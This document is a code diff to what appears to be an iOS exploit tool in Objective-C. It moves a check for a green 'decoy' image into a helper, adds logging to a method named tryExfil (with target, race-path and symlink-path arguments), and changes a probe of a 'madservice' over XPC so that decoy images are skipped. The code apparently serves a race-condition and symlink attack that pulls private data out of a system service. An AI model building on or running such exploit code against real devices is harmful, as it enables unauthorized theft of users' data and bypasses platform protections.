@@ -556,6 +556,20 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     }
 }
 
+- (BOOL)isGreenDecoyImage:(UIImage *)img
+{
+    CGImageRef cg = img.CGImage;
+    if (!cg) return YES;
+    uint8_t px[4] = {0};
+    CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+    CGContextRef ctx = CGBitmapContextCreate(px, 1, 1, 8, 4, cs,
+        (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+    CGColorSpaceRelease(cs);
+    CGContextDrawImage(ctx, CGRectMake(0, 0, CGImageGetWidth(cg), CGImageGetHeight(cg)), cg);
+    CGContextRelease(ctx);
+    return (px[0] < 50 && px[1] > 200 && px[2] < 50);
+}
+
 - (BOOL)tryExfil:(NSString *)target
         racePath:(NSString *)racePath
      symlinkPath:(NSString *)symlinkPath
@@ -606,17 +620,12 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
         NSString *text = [self textFromReply:reqs];
         if (!img) return NO;
 
-        CGImageRef cg = img.CGImage;
-        if (!cg) return NO;
-        uint8_t px[4] = {0};
-        CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
-        CGContextRef ctx = CGBitmapContextCreate(px, 1, 1, 8, 4, cs,
-            (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
-        CGColorSpaceRelease(cs);
-        CGContextDrawImage(ctx, CGRectMake(0, 0, CGImageGetWidth(cg), CGImageGetHeight(cg)), cg);
-        CGContextRelease(ctx);
-
-        BOOL isDecoy = (px[0] < 50 && px[1] > 200 && px[2] < 50);
+        BOOL isDecoy = [self isGreenDecoyImage:img];
+        if (_openLogCount < 12) {
+            _openLogCount++;
+            [self log:[NSString stringWithFormat:@"tryExfil target=%@ img=%d decoy=%d text=%lu",
+                [target lastPathComponent], img ? 1 : 0, isDecoy ? 1 : 0, (unsigned long)text.length]];
+        }
         if (isDecoy) return NO;
 
         NSString *docs = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents"];
@@ -941,10 +950,11 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
                 NSArray *madResults = sreq ? [sreq valueForKey:@"results"] : nil;
                 NSError *madError = sreq ? [sreq valueForKey:@"error"] : nil;
                 UIImage *madImg = sreq ? [self imageFromReply:@[sreq]] : nil;
-                [self log:[NSString stringWithFormat:@"probe madservice svc=%d delay=%lu results=%lu error=%@ img=%d",
+                BOOL madDecoy = madImg ? [self isGreenDecoyImage:madImg] : YES;
+                [self log:[NSString stringWithFormat:@"probe madservice svc=%d delay=%lu results=%lu error=%@ img=%d decoy=%d",
                     service ? 1 : 0, (unsigned long)attempt, (unsigned long)madResults.count,
-                    madError, madImg ? 1 : 0]];
-                if (madImg) break;
+                    madError, madImg ? 1 : 0, madDecoy ? 1 : 0]];
+                if (madImg && !madDecoy) break;
             }
         }
 
